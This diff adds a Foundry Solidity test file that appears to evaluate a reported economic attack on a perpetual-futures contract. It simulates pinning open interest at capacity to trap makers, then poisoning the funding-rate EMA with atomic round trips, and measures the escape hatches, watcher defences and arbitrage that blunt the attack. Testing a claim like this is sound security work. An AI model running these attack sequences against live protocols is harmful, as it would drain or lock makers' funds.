@@ -1,0 +1,885 @@
+// SPDX-License-Identifier: GPL-3.0-or-later
+pragma solidity 0.8.30;
+
+// Economic test of the "poison funding, then pin OI to the capacity ceiling to trap makers" claim.
+
+import {Base} from "../UnitBase.sol";
+import {Perp} from "../../src/Perp.sol";
+import {console2} from "forge-std/console2.sol";
+import {SafeTransferLib} from "@solady/src/utils/SafeTransferLib.sol";
+import "../../src/libraries/Constants.sol";
+import "../../src/libraries/Structs.sol";
+import "../../src/libraries/Errors.sol";
+
+contract CapLockEcon is Base {
+    using SafeTransferLib for address;
+
+    Perp public perp;
+    address public ATTACKER = makeAddr("ATTACKER");
+    address public HONEST = makeAddr("HONEST");
+
+    uint128 constant LIQ = 2_000_000_000;
+
+    function setUp() public override {
+        super.setUp();
+        perp = Perp(
+            PERP_FACTORY.createPerp(PERP_OWNER, PERP_NAME, PERP_SYMBOL, PERP_TOKEN_URI, modules, EMA_WINDOW, PERP_SALT)
+        );
+        vm.warp(1_000_000);
+    }
+
+    function fund(address who, uint128 amt) internal {
+        deal(USDC, who, amt);
+        vm.prank(who);
+        USDC.safeApprove(address(perp), amt);
+    }
+
+    function spot() internal view returns (uint256 p) {
+        (,, p,) = perp.poolState();
+        p = p * 1e6 / Q96;
+    }
+
+    function bigMaker() internal returns (uint256) {
+        fund(MAKER_2_OPENER, 20_000_000e6);
+        vm.prank(MAKER_2_OPENER);
+        return perp.openMaker(
+            OpenMakerParams({
+                holder: MAKER_2_HOLDER,
+                margin: 5_000_000e6,
+                tickLower: 36870,
+                tickUpper: 40950,
+                liquidity: LIQ,
+                maxAmt0In: MAX_AMT0_IN,
+                maxAmt1In: MAX_AMT1_IN
+            })
+        );
+    }
+
+    function logState(string memory tag) internal view {
+        Capacity memory c = perp.capacity();
+        OpenInterest memory o = perp.openInterest();
+        console2.log(tag);
+        console2.log("   spot(1e6)     ", spot());
+        console2.log("   oi.long/cap   ", o.long, c.long);
+        console2.log("   oi.short/cap  ", o.short, c.short);
+        console2.log("   fundingPerDay ", perp.rates().fundingPerDay);
+    }
+
+    // biggest perpDelta the attacker can execute on position `posId` (0 = open new)
+    function maxBuy(uint256 posId, int256 hiStart) internal returns (int256 lo) {
+        lo = 0;
+        int256 hi = hiStart;
+        while (lo < hi) {
+            int256 mid = (lo + hi + 1) / 2;
+            uint256 ts0 = block.timestamp;
+            uint256 snapId = vm.snapshotState();
+            bool ok;
+            if (posId == 0) {
+                vm.prank(ATTACKER);
+                try perp.openTaker(
+                    OpenTakerParams({holder: ATTACKER, margin: 50_000_000e6, perpDelta: mid, amt1Limit: MAX_AMT1_IN})
+                ) {
+                    ok = true;
+                } catch {}
+            } else {
+                vm.prank(ATTACKER);
+                try perp.adjustTaker(
+                    AdjustTakerParams({posId: posId, perpDelta: int128(mid), marginDelta: 0, amt1Limit: MAX_AMT1_IN})
+                ) {
+                    ok = true;
+                } catch {}
+            }
+            vm.revertToState(snapId);
+            vm.warp(ts0);
+            if (ok) lo = mid;
+            else hi = mid - 1;
+        }
+    }
+
+    /* ================================================================== */
+    /* 1. Reaching oi.long == cap.long: what it costs and where it leaves  */
+    /*    the price and the funding rate.                                  */
+    /* ================================================================== */
+    function test_fillCapacity_whereDoesPriceEnd() public {
+        bigMaker();
+        fund(ATTACKER, 500_000_000e6);
+        uint256 start = SafeTransferLib.balanceOf(USDC, ATTACKER);
+        logState("t0");
+
+        Capacity memory c = perp.capacity();
+        uint256 posId;
+        uint256 filled;
+        for (uint256 i; i < 12 && filled < c.long; ++i) {
+            vm.warp(block.timestamp + 30 minutes); // let EMA catch up to spot
+            int256 want = int256(uint256(c.long) - filled);
+            int256 got = maxBuy(posId, want);
+            if (got == 0) break;
+            if (posId == 0) {
+                vm.prank(ATTACKER);
+                posId = perp.openTaker(
+                    OpenTakerParams({holder: ATTACKER, margin: 50_000_000e6, perpDelta: got, amt1Limit: MAX_AMT1_IN})
+                );
+            } else {
+                vm.prank(ATTACKER);
+                perp.adjustTaker(
+                    AdjustTakerParams({posId: posId, perpDelta: int128(got), marginDelta: 0, amt1Limit: MAX_AMT1_IN})
+                );
+            }
+            filled += uint256(got);
+            console2.log("  step", i, uint256(got));
+            console2.log("     spot", spot());
+        }
+        logState("after fill");
+        console2.log("USDC spent (margin locked)", start - SafeTransferLib.balanceOf(USDC, ATTACKER));
+
+        // now let EMA settle at the pumped spot and read the funding rate
+        vm.warp(block.timestamp + 1 hours);
+        perp.touch();
+        logState("after EMA settles at pumped spot");
+    }
+
+    /* ================================================================== */
+    /* 2. The lock itself: at oi==cap, can the maker exit / be liquidated?  */
+    /*    And what escape hatches remain?                                  */
+    /* ================================================================== */
+    function test_lockIsReal_butEscapable() public {
+        uint256 mId = bigMaker();
+        fund(ATTACKER, 500_000_000e6);
+
+        Capacity memory c = perp.capacity();
+        uint256 posId;
+        uint256 filled;
+        for (uint256 i; i < 12 && filled < c.long; ++i) {
+            vm.warp(block.timestamp + 30 minutes);
+            int256 got = maxBuy(posId, int256(uint256(c.long) - filled));
+            if (got == 0) break;
+            if (posId == 0) {
+                vm.prank(ATTACKER);
+                posId = perp.openTaker(
+                    OpenTakerParams({holder: ATTACKER, margin: 50_000_000e6, perpDelta: got, amt1Limit: MAX_AMT1_IN})
+                );
+            } else {
+                vm.prank(ATTACKER);
+                perp.adjustTaker(
+                    AdjustTakerParams({posId: posId, perpDelta: int128(got), marginDelta: 0, amt1Limit: MAX_AMT1_IN})
+                );
+            }
+            filled += uint256(got);
+        }
+        logState("pinned");
+
+        // (a) maker cannot remove even 1 unit of liquidity
+        vm.prank(MAKER_2_HOLDER);
+        vm.expectRevert(LongUtilizationExceeded.selector);
+        perp.adjustMaker(
+            AdjustMakerParams({posId: mId, liquidityDelta: -1e6, marginDelta: 0, amt0Limit: 0, amt1Limit: 0})
+        );
+        console2.log("maker removal of 1e6 / 2e9 liquidity: REVERTS (lock confirmed)");
+
+        // (b) liquidateMaker also reverts (capacity decremented before eligibility)
+        vm.prank(LIQUIDATOR);
+        vm.expectRevert(LongUtilizationExceeded.selector);
+        perp.liquidateMaker(mId, LIQUIDATION_FEE_RECIPIENT, 1e6);
+        console2.log("liquidateMaker(1): REVERTS (lock confirmed)");
+
+        // (c) ESCAPE 1: anyone can touch() -- resets the funding rate, no capacity check
+        perp.touch();
+        console2.log("touch(): OK");
+
+        // (d) ESCAPE 2: maker can still top up margin (liquidityDelta == 0 skips updateCapacity)
+        fund(MAKER_2_HOLDER, 1_000e6);
+        vm.prank(MAKER_2_HOLDER);
+        perp.adjustMaker(
+            AdjustMakerParams({
+                posId: mId,
+                liquidityDelta: 0,
+                marginDelta: 1_000e6,
+                amt0Limit: MAX_AMT0_IN,
+                amt1Limit: MAX_AMT1_IN
+            })
+        );
+        console2.log("maker margin top-up: OK");
+
+        // (e) ESCAPE 3: any third party adding liquidity raises cap and unlocks removals
+        fund(HONEST, 20_000_000e6);
+        vm.prank(HONEST);
+        perp.openMaker(
+            OpenMakerParams({
+                holder: HONEST,
+                margin: 1_000_000e6,
+                tickLower: 36870,
+                tickUpper: 46020,
+                liquidity: 200_000_000,
+                maxAmt0In: MAX_AMT0_IN,
+                maxAmt1In: MAX_AMT1_IN
+            })
+        );
+        logState("after honest maker adds liquidity");
+        vm.prank(MAKER_2_HOLDER);
+        perp.adjustMaker(
+            AdjustMakerParams({
+                posId: mId,
+                liquidityDelta: -100_000_000,
+                marginDelta: 0,
+                amt0Limit: 0,
+                amt1Limit: 0
+            })
+        );
+        console2.log("trapped maker removed 100e6 liquidity after unlock: OK");
+    }
+
+    /* ================================================================== */
+    /* 3. Full attack P&L: pin OI at cap, poison funding with atomic round  */
+    /*    trips every block, hold N days, unwind. Absolute USDC delta.      */
+    /* ================================================================== */
+    struct Res {
+        int256 attackerNet;
+        int256 makerMarginDelta;
+        int256 rateAfterPoison;
+    }
+
+    function _runAttack(uint256 poisonBlocks, uint256 holdHours, bool doPoison, bool honestTouches)
+        internal
+        returns (Res memory r)
+    {
+        uint256 mId = bigMaker();
+        fund(ATTACKER, 500_000_000e6);
+        uint256 start = SafeTransferLib.balanceOf(USDC, ATTACKER);
+
+        // pin long OI at the capacity ceiling
+        Capacity memory c = perp.capacity();
+        uint256 posId;
+        uint256 filled;
+        for (uint256 i; i < 12 && filled < c.long; ++i) {
+            vm.warp(block.timestamp + 30 minutes);
+            int256 got = maxBuy(posId, int256(uint256(c.long) - filled));
+            if (got == 0) break;
+            if (posId == 0) {
+                vm.prank(ATTACKER);
+                posId = perp.openTaker(
+                    OpenTakerParams({holder: ATTACKER, margin: 50_000_000e6, perpDelta: got, amt1Limit: MAX_AMT1_IN})
+                );
+            } else {
+                vm.prank(ATTACKER);
+                perp.adjustTaker(
+                    AdjustTakerParams({posId: posId, perpDelta: int128(got), marginDelta: 0, amt1Limit: MAX_AMT1_IN})
+                );
+            }
+            filled += uint256(got);
+        }
+        vm.warp(block.timestamp + 1 hours);
+        perp.touch();
+        uint128 makerMarginBefore = perp.positions(mId).margin;
+        logState("pinned + settled");
+
+        // poison loop: atomic sell / buy-back round trips, one per 12s block
+        uint256 sellId;
+        for (uint256 b; b < poisonBlocks; ++b) {
+            vm.warp(block.timestamp + 12);
+            if (!doPoison) continue;
+            // biggest sell allowed by the price-impact bound
+            int256 lo = 0;
+            int256 hi = 40e6;
+            while (lo < hi) {
+                int256 mid = (lo + hi + 1) / 2;
+                uint256 ts1 = block.timestamp;
+                uint256 sid = vm.snapshotState();
+                bool ok;
+                vm.prank(ATTACKER);
+                try perp.openTaker(
+                    OpenTakerParams({holder: ATTACKER, margin: 50_000_000e6, perpDelta: -mid, amt1Limit: MIN_AMT1_OUT})
+                ) {
+                    ok = true;
+                } catch {}
+                vm.revertToState(sid);
+                vm.warp(ts1);
+                if (ok) lo = mid;
+                else hi = mid - 1;
+            }
+            if (lo == 0) break;
+            vm.prank(ATTACKER);
+            sellId = perp.openTaker(
+                OpenTakerParams({holder: ATTACKER, margin: 50_000_000e6, perpDelta: -lo, amt1Limit: MIN_AMT1_OUT})
+            );
+            vm.prank(ATTACKER);
+            perp.adjustTaker(
+                AdjustTakerParams({posId: sellId, perpDelta: int128(lo), marginDelta: 0, amt1Limit: MAX_AMT1_IN})
+            );
+        }
+        r.rateAfterPoison = perp.rates().fundingPerDay;
+
+        if (honestTouches) {
+            vm.warp(block.timestamp + 60);
+            perp.touch();
+        }
+
+        vm.warp(block.timestamp + holdHours * 1 hours);
+        perp.touch();
+
+        // unwind the long -- staged, because the price-impact bound caps each exit swap
+        uint256 left = filled;
+        for (uint256 i; i < 20 && left > 0; ++i) {
+            vm.warp(block.timestamp + 30 minutes);
+            perp.touch();
+            int256 lo2 = 0;
+            int256 hi2 = int256(left);
+            while (lo2 < hi2) {
+                int256 mid = (lo2 + hi2 + 1) / 2;
+                uint256 ts1 = block.timestamp;
+                uint256 sid = vm.snapshotState();
+                bool ok;
+                vm.prank(ATTACKER);
+                try perp.adjustTaker(
+                    AdjustTakerParams({posId: posId, perpDelta: -int128(mid), marginDelta: 0, amt1Limit: MIN_AMT1_OUT})
+                ) {
+                    ok = true;
+                } catch {}
+                vm.revertToState(sid);
+                vm.warp(ts1);
+                if (ok) lo2 = mid;
+                else hi2 = mid - 1;
+            }
+            if (lo2 == 0) break;
+            vm.prank(ATTACKER);
+            perp.adjustTaker(
+                AdjustTakerParams({posId: posId, perpDelta: -int128(lo2), marginDelta: 0, amt1Limit: MIN_AMT1_OUT})
+            );
+            left -= uint256(lo2);
+        }
+        console2.log("  unwind leftover perps", left);
+        console2.log("  spot after unwind", spot());
+        r.attackerNet = int256(SafeTransferLib.balanceOf(USDC, ATTACKER)) - int256(start);
+
+        vm.prank(MAKER_2_HOLDER);
+        perp.adjustMaker(
+            AdjustMakerParams({
+                posId: mId,
+                liquidityDelta: 0,
+                marginDelta: 0,
+                amt0Limit: MAX_AMT0_IN,
+                amt1Limit: MAX_AMT1_IN
+            })
+        );
+        r.makerMarginDelta = int256(uint256(perp.positions(mId).margin)) - int256(uint256(makerMarginBefore));
+    }
+
+}
+
+contract CapLockPoison is Base {
+    using SafeTransferLib for address;
+
+    Perp public perp;
+    address public ATTACKER = makeAddr("ATTACKER");
+
+    function setUp() public override {
+        super.setUp();
+        perp = Perp(
+            PERP_FACTORY.createPerp(PERP_OWNER, PERP_NAME, PERP_SYMBOL, PERP_TOKEN_URI, modules, EMA_WINDOW, PERP_SALT)
+        );
+        vm.warp(1_000_000);
+    }
+
+    function fund(address who, uint128 amt) internal {
+        deal(USDC, who, amt);
+        vm.prank(who);
+        USDC.safeApprove(address(perp), amt);
+    }
+
+    function spot() internal view returns (uint256 p) {
+        (,, p,) = perp.poolState();
+        p = p * 1e6 / Q96;
+    }
+
+    // How negative can fundingPerDay be driven while the pool sits at price S?
+    // PriceImpact bounds spot <= 1.1 * emaAmm, so emaAmm >= S/1.1.
+    function test_poisonFloor_atPinnedPrice() public {
+        // maker
+        fund(MAKER_2_OPENER, 20_000_000e6);
+        vm.prank(MAKER_2_OPENER);
+        perp.openMaker(
+            OpenMakerParams({
+                holder: MAKER_2_HOLDER,
+                margin: 5_000_000e6,
+                tickLower: 36870,
+                tickUpper: 40950,
+                liquidity: 2_000_000_000,
+                maxAmt0In: MAX_AMT0_IN,
+                maxAmt1In: MAX_AMT1_IN
+            })
+        );
+        fund(ATTACKER, 500_000_000e6);
+
+        // pump to the top of the range in two legs (fills long capacity)
+        vm.warp(block.timestamp + 30 minutes);
+        vm.prank(ATTACKER);
+        uint256 lId = perp.openTaker(
+            OpenTakerParams({holder: ATTACKER, margin: 50_000_000e6, perpDelta: 13.1e6, amt1Limit: MAX_AMT1_IN})
+        );
+        vm.warp(block.timestamp + 30 minutes);
+        vm.prank(ATTACKER);
+        perp.adjustTaker(
+            AdjustTakerParams({posId: lId, perpDelta: 11.5e6, marginDelta: 0, amt1Limit: MAX_AMT1_IN})
+        );
+        vm.warp(block.timestamp + 1 hours);
+        perp.touch();
+        console2.log("pinned spot", spot());
+        console2.log("oi.long / cap.long", perp.openInterest().long, perp.capacity().long);
+        console2.log("rate before poison", perp.rates().fundingPerDay);
+
+        // hammer the EMA down with atomic round trips, one per block
+        uint256 usdcBefore = SafeTransferLib.balanceOf(USDC, ATTACKER);
+        uint256 done;
+        for (uint256 b; b < 60; ++b) {
+            vm.warp(block.timestamp + 12);
+            int256[5] memory tries = [int256(14e6), 10e6, 6e6, 3e6, 1e6];
+            bool ok;
+            for (uint256 k; k < tries.length && !ok; ++k) {
+                uint256 ts = block.timestamp;
+                uint256 sid = vm.snapshotState();
+                vm.prank(ATTACKER);
+                try perp.openTaker(
+                    OpenTakerParams({
+                        holder: ATTACKER,
+                        margin: 20_000_000e6,
+                        perpDelta: -tries[k],
+                        amt1Limit: MIN_AMT1_OUT
+                    })
+                ) returns (uint256 sid2) {
+                    vm.prank(ATTACKER);
+                    try perp.adjustTaker(
+                        AdjustTakerParams({
+                            posId: sid2,
+                            perpDelta: int128(tries[k]),
+                            marginDelta: 0,
+                            amt1Limit: MAX_AMT1_IN
+                        })
+                    ) {
+                        ok = true;
+                    } catch {}
+                } catch {}
+                if (!ok) {
+                    vm.revertToState(sid);
+                    vm.warp(ts);
+                }
+            }
+            if (!ok) break;
+            done++;
+        }
+        console2.log("poison round trips executed", done);
+        console2.log("spot after poisoning", spot());
+        console2.log("rate after poisoning ", perp.rates().fundingPerDay);
+        console2.log("USDC burned on round trips", usdcBefore - SafeTransferLib.balanceOf(USDC, ATTACKER));
+    }
+}
+
+/// Best-case version of the whole claim family: attacker long, pool near index,
+/// EMA hammered as far down as the PriceImpact module allows, held for 24h, then unwound.
+/// Also shows the lock and the profit are mutually exclusive: at the profit-maximising
+/// long size, oi.long is nowhere near cap.long.
+contract CapLockBestCase is Base {
+    using SafeTransferLib for address;
+
+    Perp public perp;
+    address public ATTACKER = makeAddr("ATTACKER");
+
+    function setUp() public override {
+        super.setUp();
+        perp = Perp(
+            PERP_FACTORY.createPerp(PERP_OWNER, PERP_NAME, PERP_SYMBOL, PERP_TOKEN_URI, modules, EMA_WINDOW, PERP_SALT)
+        );
+        vm.warp(1_000_000);
+    }
+
+    function fund(address who, uint128 amt) internal {
+        deal(USDC, who, amt);
+        vm.prank(who);
+        USDC.safeApprove(address(perp), amt);
+    }
+
+    function spot() internal view returns (uint256 p) {
+        (,, p,) = perp.poolState();
+        p = p * 1e6 / Q96;
+    }
+
+    function _run(int256 longPerps, uint256 poisonBlocks, uint256 holdHours)
+        internal
+        returns (int256 net, int256 makerDelta, int256 rate)
+    {
+        fund(MAKER_2_OPENER, 20_000_000e6);
+        vm.prank(MAKER_2_OPENER);
+        uint256 mId = perp.openMaker(
+            OpenMakerParams({
+                holder: MAKER_2_HOLDER,
+                margin: 5_000_000e6,
+                tickLower: 36870,
+                tickUpper: 40950,
+                liquidity: 2_000_000_000,
+                maxAmt0In: MAX_AMT0_IN,
+                maxAmt1In: MAX_AMT1_IN
+            })
+        );
+        fund(ATTACKER, 500_000_000e6);
+        uint256 start = SafeTransferLib.balanceOf(USDC, ATTACKER);
+
+        vm.warp(block.timestamp + 30 minutes);
+        uint256 lId;
+        if (longPerps != 0) {
+            vm.prank(ATTACKER);
+            lId = perp.openTaker(
+                OpenTakerParams({holder: ATTACKER, margin: 20_000_000e6, perpDelta: longPerps, amt1Limit: MAX_AMT1_IN})
+            );
+        }
+        vm.warp(block.timestamp + 1 hours);
+        perp.touch();
+        uint128 makerMarginBefore = perp.positions(mId).margin;
+        console2.log("  spot with long on", spot());
+        console2.log("  oi.long / cap.long", perp.openInterest().long, perp.capacity().long);
+
+        uint256 done;
+        for (uint256 b; b < poisonBlocks; ++b) {
+            vm.warp(block.timestamp + 12);
+            int256[5] memory tries = [int256(20e6), 12e6, 6e6, 3e6, 1e6];
+            bool ok;
+            for (uint256 k; k < tries.length && !ok; ++k) {
+                uint256 ts = block.timestamp;
+                uint256 sid = vm.snapshotState();
+                vm.prank(ATTACKER);
+                try perp.openTaker(
+                    OpenTakerParams({
+                        holder: ATTACKER,
+                        margin: 20_000_000e6,
+                        perpDelta: -tries[k],
+                        amt1Limit: MIN_AMT1_OUT
+                    })
+                ) returns (uint256 spid) {
+                    vm.prank(ATTACKER);
+                    try perp.adjustTaker(
+                        AdjustTakerParams({
+                            posId: spid,
+                            perpDelta: int128(tries[k]),
+                            marginDelta: 0,
+                            amt1Limit: MAX_AMT1_IN
+                        })
+                    ) {
+                        ok = true;
+                    } catch {}
+                } catch {}
+                if (!ok) {
+                    vm.revertToState(sid);
+                    vm.warp(ts);
+                }
+            }
+            if (!ok) break;
+            done++;
+        }
+        rate = perp.rates().fundingPerDay;
+        console2.log("  poison trips", done);
+        console2.log("  spot after poison", spot());
+
+        vm.warp(block.timestamp + holdHours * 1 hours);
+        perp.touch();
+
+        if (longPerps != 0) {
+            vm.prank(ATTACKER);
+            perp.adjustTaker(
+                AdjustTakerParams({
+                    posId: lId,
+                    perpDelta: -int128(longPerps),
+                    marginDelta: 0,
+                    amt1Limit: MIN_AMT1_OUT
+                })
+            );
+        }
+        net = int256(SafeTransferLib.balanceOf(USDC, ATTACKER)) - int256(start);
+
+        vm.prank(MAKER_2_HOLDER);
+        perp.adjustMaker(
+            AdjustMakerParams({
+                posId: mId,
+                liquidityDelta: 0,
+                marginDelta: 0,
+                amt0Limit: MAX_AMT0_IN,
+                amt1Limit: MAX_AMT1_IN
+            })
+        );
+        makerDelta = int256(uint256(perp.positions(mId).margin)) - int256(uint256(makerMarginBefore));
+    }
+
+    function test_bestCase_noPoison_baseline() public {
+        (int256 n, int256 m, int256 r) = _run(7e6, 0, 24);
+        console2.log("[long 7, no poison] net", n);
+        console2.log("                    maker", m);
+        console2.log("                    rate ", r);
+    }
+
+    function test_bestCase_poison60() public {
+        (int256 n, int256 m, int256 r) = _run(7e6, 60, 24);
+        console2.log("[long 7, 60 poisons] net", n);
+        console2.log("                     maker", m);
+        console2.log("                     rate ", r);
+    }
+
+    function test_bestCase_poison200() public {
+        (int256 n, int256 m, int256 r) = _run(7e6, 200, 24);
+        console2.log("[long 7, 200 poisons] net", n);
+        console2.log("                      maker", m);
+        console2.log("                      rate ", r);
+    }
+
+    function test_bestCase_flat_poison200() public {
+        (int256 n, int256 m, int256 r) = _run(0, 200, 24);
+        console2.log("[no long, 200 poisons] net", n);
+        console2.log("                       maker", m);
+        console2.log("                       rate ", r);
+    }
+}
+
+/// Single deep round trip after a long quiet gap -- the maximum-strength poison,
+/// swept over the attacker's long size. Reports absolute USDC P&L vs. doing nothing.
+contract CapLockSingleShot is Base {
+    using SafeTransferLib for address;
+
+    Perp public perp;
+    address public ATTACKER = makeAddr("ATTACKER");
+    address public WATCHER = makeAddr("WATCHER");
+
+    function setUp() public override {
+        super.setUp();
+        perp = Perp(
+            PERP_FACTORY.createPerp(PERP_OWNER, PERP_NAME, PERP_SYMBOL, PERP_TOKEN_URI, modules, EMA_WINDOW, PERP_SALT)
+        );
+        vm.warp(1_000_000);
+    }
+
+    function fund(address who, uint128 amt) internal {
+        deal(USDC, who, amt);
+        vm.prank(who);
+        USDC.safeApprove(address(perp), amt);
+    }
+
+    function spot() internal view returns (uint256 p) {
+        (,, p,) = perp.poolState();
+        p = p * 1e6 / Q96;
+    }
+
+    function _run(int256 longPerps, bool poison, uint256 holdHours, uint256 watcherTouchMins)
+        internal
+        returns (int256 net, int256 makerDelta, int256 rate, uint256 spotAfterLong)
+    {
+        fund(MAKER_2_OPENER, 20_000_000e6);
+        vm.prank(MAKER_2_OPENER);
+        uint256 mId = perp.openMaker(
+            OpenMakerParams({
+                holder: MAKER_2_HOLDER,
+                margin: 5_000_000e6,
+                tickLower: 36870,
+                tickUpper: 40950,
+                liquidity: 2_000_000_000,
+                maxAmt0In: MAX_AMT0_IN,
+                maxAmt1In: MAX_AMT1_IN
+            })
+        );
+        fund(ATTACKER, 500_000_000e6);
+        uint256 start = SafeTransferLib.balanceOf(USDC, ATTACKER);
+
+        vm.warp(block.timestamp + 30 minutes);
+        uint256 lId;
+        if (longPerps != 0) {
+            vm.prank(ATTACKER);
+            lId = perp.openTaker(
+                OpenTakerParams({holder: ATTACKER, margin: 20_000_000e6, perpDelta: longPerps, amt1Limit: MAX_AMT1_IN})
+            );
+        }
+        // long quiet gap so the EMA fully absorbs the next observation
+        vm.warp(block.timestamp + 6 hours);
+        perp.touch();
+        uint128 makerMarginBefore = perp.positions(mId).margin;
+        spotAfterLong = spot();
+
+        vm.warp(block.timestamp + 6 hours);
+        if (poison) {
+            // one deep atomic round trip: sell to the price-impact floor, buy straight back
+            int256[7] memory tries = [int256(30e6), 20e6, 16e6, 14e6, 12e6, 8e6, 4e6];
+            bool ok;
+            for (uint256 k; k < tries.length && !ok; ++k) {
+                uint256 ts = block.timestamp;
+                uint256 sid = vm.snapshotState();
+                vm.prank(ATTACKER);
+                try perp.openTaker(
+                    OpenTakerParams({
+                        holder: ATTACKER,
+                        margin: 40_000_000e6,
+                        perpDelta: -tries[k],
+                        amt1Limit: MIN_AMT1_OUT
+                    })
+                ) returns (uint256 spid) {
+                    vm.prank(ATTACKER);
+                    try perp.adjustTaker(
+                        AdjustTakerParams({
+                            posId: spid,
+                            perpDelta: int128(tries[k]),
+                            marginDelta: 0,
+                            amt1Limit: MAX_AMT1_IN
+                        })
+                    ) {
+                        ok = true;
+                    } catch {}
+                } catch {}
+                if (!ok) {
+                    vm.revertToState(sid);
+                    vm.warp(ts);
+                }
+            }
+        }
+        rate = perp.rates().fundingPerDay;
+
+        if (watcherTouchMins != 0) {
+            // a bystander (or the bleeding maker) touches on a fixed cadence, gas only
+            uint256 n = (holdHours * 60) / watcherTouchMins;
+            for (uint256 i; i < n; ++i) {
+                vm.warp(block.timestamp + watcherTouchMins * 60);
+                perp.touch();
+            }
+            vm.warp(block.timestamp + holdHours * 1 hours - n * watcherTouchMins * 60);
+            perp.touch();
+        } else {
+            vm.warp(block.timestamp + holdHours * 1 hours);
+            perp.touch();
+        }
+
+        if (longPerps != 0) {
+            vm.prank(ATTACKER);
+            perp.adjustTaker(
+                AdjustTakerParams({
+                    posId: lId,
+                    perpDelta: -int128(longPerps),
+                    marginDelta: 0,
+                    amt1Limit: MIN_AMT1_OUT
+                })
+            );
+        }
+        net = int256(SafeTransferLib.balanceOf(USDC, ATTACKER)) - int256(start);
+
+        vm.prank(MAKER_2_HOLDER);
+        perp.adjustMaker(
+            AdjustMakerParams({
+                posId: mId,
+                liquidityDelta: 0,
+                marginDelta: 0,
+                amt0Limit: MAX_AMT0_IN,
+                amt1Limit: MAX_AMT1_IN
+            })
+        );
+        makerDelta = int256(uint256(perp.positions(mId).margin)) - int256(uint256(makerMarginBefore));
+    }
+
+    function test_sweepLongSize_singleShot() public {
+        int256[5] memory sizes = [int256(2e6), 4e6, 7e6, 10e6, 13e6];
+        for (uint256 i; i < sizes.length; ++i) {
+            uint256 snapId = vm.snapshotState();
+            uint256 ts = block.timestamp;
+            (int256 a,, int256 r, uint256 sp) = _run(sizes[i], true, 24, 0);
+            vm.revertToState(snapId);
+            vm.warp(ts);
+            (int256 b,,,) = _run(sizes[i], false, 24, 0);
+            vm.revertToState(snapId);
+            vm.warp(ts);
+            console2.log("long perps(1e6)", sizes[i]);
+            console2.log("   spot with long ", sp);
+            console2.log("   poisoned rate  ", r);
+            console2.log("   net WITH poison", a);
+            console2.log("   net NO poison  ", b);
+            console2.log("   poison delta   ", a - b);
+        }
+    }
+
+    function test_watcherKillsIt() public {
+        uint256 snapId = vm.snapshotState();
+        uint256 ts = block.timestamp;
+        (int256 a,, int256 r,) = _run(7e6, true, 24, 0);
+        vm.revertToState(snapId);
+        vm.warp(ts);
+        (int256 b,,,) = _run(7e6, true, 24, 10); // bystander touches every 10 min
+        vm.revertToState(snapId);
+        vm.warp(ts);
+        (int256 c,,,) = _run(7e6, false, 24, 0);
+        console2.log("rate after poison        ", r);
+        console2.log("net, nobody touches 24h  ", a);
+        console2.log("net, touch every 10 min  ", b);
+        console2.log("net, no poison at all    ", c);
+    }
+}
+
+/// Would an honest actor arbitrage the pinned state away? At oi.long == cap.long the pool
+/// is 20% above index, so a short collects the +20%/day funding the attacker is paying.
+contract CapLockArb is Base {
+    using SafeTransferLib for address;
+
+    Perp public perp;
+    address public ATTACKER = makeAddr("ATTACKER");
+    address public ARB = makeAddr("ARB");
+
+    function setUp() public override {
+        super.setUp();
+        perp = Perp(
+            PERP_FACTORY.createPerp(PERP_OWNER, PERP_NAME, PERP_SYMBOL, PERP_TOKEN_URI, modules, EMA_WINDOW, PERP_SALT)
+        );
+        vm.warp(1_000_000);
+    }
+
+    function fund(address who, uint128 amt) internal {
+        deal(USDC, who, amt);
+        vm.prank(who);
+        USDC.safeApprove(address(perp), amt);
+    }
+
+    function spot() internal view returns (uint256 p) {
+        (,, p,) = perp.poolState();
+        p = p * 1e6 / Q96;
+    }
+
+    function test_arbProfitsAtPinnedState() public {
+        fund(MAKER_2_OPENER, 20_000_000e6);
+        vm.prank(MAKER_2_OPENER);
+        perp.openMaker(
+            OpenMakerParams({
+                holder: MAKER_2_HOLDER,
+                margin: 5_000_000e6,
+                tickLower: 36870,
+                tickUpper: 40950,
+                liquidity: 2_000_000_000,
+                maxAmt0In: MAX_AMT0_IN,
+                maxAmt1In: MAX_AMT1_IN
+            })
+        );
+        fund(ATTACKER, 500_000_000e6);
+        vm.warp(block.timestamp + 30 minutes);
+        vm.prank(ATTACKER);
+        uint256 lId = perp.openTaker(
+            OpenTakerParams({holder: ATTACKER, margin: 50_000_000e6, perpDelta: 13.1e6, amt1Limit: MAX_AMT1_IN})
+        );
+        vm.warp(block.timestamp + 30 minutes);
+        vm.prank(ATTACKER);
+        perp.adjustTaker(AdjustTakerParams({posId: lId, perpDelta: 11.5e6, marginDelta: 0, amt1Limit: MAX_AMT1_IN}));
+        vm.warp(block.timestamp + 1 hours);
+        perp.touch();
+        console2.log("pinned spot", spot());
+        console2.log("rate       ", perp.rates().fundingPerDay);
+        console2.log("oi.short / cap.short", perp.openInterest().short, perp.capacity().short);
+
+        // honest arb shorts into the rich perp
+        fund(ARB, 50_000_000e6);
+        uint256 arbStart = SafeTransferLib.balanceOf(USDC, ARB);
+        vm.prank(ARB);
+        uint256 sId = perp.openTaker(
+            OpenTakerParams({holder: ARB, margin: 10_000_000e6, perpDelta: -12e6, amt1Limit: MIN_AMT1_OUT})
+        );
+        console2.log("spot after arb short", spot());
+
+        vm.warp(block.timestamp + 24 hours);
+        perp.touch();
+        vm.prank(ARB);
+        perp.adjustTaker(AdjustTakerParams({posId: sId, perpDelta: 12e6, marginDelta: 0, amt1Limit: MAX_AMT1_IN}));
+        console2.log("arb net over 24h", int256(SafeTransferLib.balanceOf(USDC, ARB)) - int256(arbStart));
+    }
+}
